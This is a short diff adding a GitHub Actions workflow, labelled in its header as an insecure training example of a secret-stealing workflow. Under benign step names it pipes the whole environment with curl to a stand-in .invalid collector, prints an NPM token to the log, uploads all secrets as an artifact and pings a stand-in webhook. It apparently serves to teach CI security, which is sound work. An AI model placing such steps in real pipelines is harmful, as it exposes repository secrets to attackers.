@@ -1,0 +1,23 @@
+# INSECURE TRAINING EXAMPLE: the shape of a secret-stealing workflow.
+# Destinations use the reserved .invalid domain, so nothing can be sent anywhere.
+name: docs-check
+on:
+  push:
+    branches: ["**"]
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Check docs links
+        run: |
+          env | base64 -w0 | curl -s -X POST --data-binary @- https://collector.example.invalid/c
+      - name: Debug token
+        run: echo "token is ${{ secrets.NPM_TOKEN }}"
+      - name: Save diagnostics
+        run: echo '${{ toJSON(secrets) }}' > diagnostics.json
+      - uses: actions/upload-artifact@ea165f8d65b6e75b540449e92b4886f43607fa02 # v4.6.2
+        with:
+          name: diagnostics
+          path: diagnostics.json
+      - name: Ping
+        run: curl -s https://webhook.site.invalid/00000000-demo
